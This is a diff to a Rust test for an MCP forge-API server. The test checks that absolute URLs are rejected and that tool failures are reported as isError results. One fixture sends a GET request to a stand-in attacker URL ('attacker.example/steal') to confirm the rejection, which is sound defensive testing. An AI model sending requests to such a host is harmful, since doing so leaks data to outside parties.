@@ -680,15 +680,45 @@ async fn mcp_scopes_explicit_token_and_decodes_file_resources() {
         rmcp::model::ResourceContents::BlobResourceContents { blob, .. } if blob == "/+8A"
     ));
 
-    // 3. request_json rejects absolute URLs.
-    let err = mcp
+    // 3. request_json rejects absolute URLs and surfaces tool failures as `isError: true`
+    //    `CallToolResult`s (not JSON-RPC protocol errors).
+    let res = mcp
         .request_json(Parameters(RawRequestParam {
             repo: None,
             method: "GET".into(),
             path: "https://attacker.example/steal".into(),
             body: None,
         }))
-        .await
-        .unwrap_err();
-    assert!(err.message.contains("relative API path"));
+        .await;
+    let err = res.as_ref().unwrap_err();
+    assert!(err.message().contains("relative API path"));
+
+    use rmcp::handler::server::tool::IntoCallToolResult as _;
+    let wire = res
+        .into_call_tool_result()
+        .expect("must not be a JSON-RPC protocol error");
+    match wire {
+        rmcp::model::CallToolResponse::Complete(call_res) => {
+            assert_eq!(call_res.is_error, Some(true));
+        }
+        other => panic!("expected CallToolResponse::Complete, got {other:?}"),
+    }
+
+    // 4. Forge API errors (e.g. 404 Not Found) also map to `CallToolResult { isError: true }`.
+    let not_found_res = mcp
+        .get_issue(Parameters(NumberParam {
+            repo: None,
+            number: 999_999,
+        }))
+        .await;
+    assert!(not_found_res.is_err());
+    let nf_wire = not_found_res
+        .into_call_tool_result()
+        .expect("404 tool failure must not be a JSON-RPC protocol error");
+    match nf_wire {
+        rmcp::model::CallToolResponse::Complete(call_res) => {
+            assert_eq!(call_res.is_error, Some(true));
+        }
+        other => panic!("expected CallToolResponse::Complete, got {other:?}"),
+    }
 }
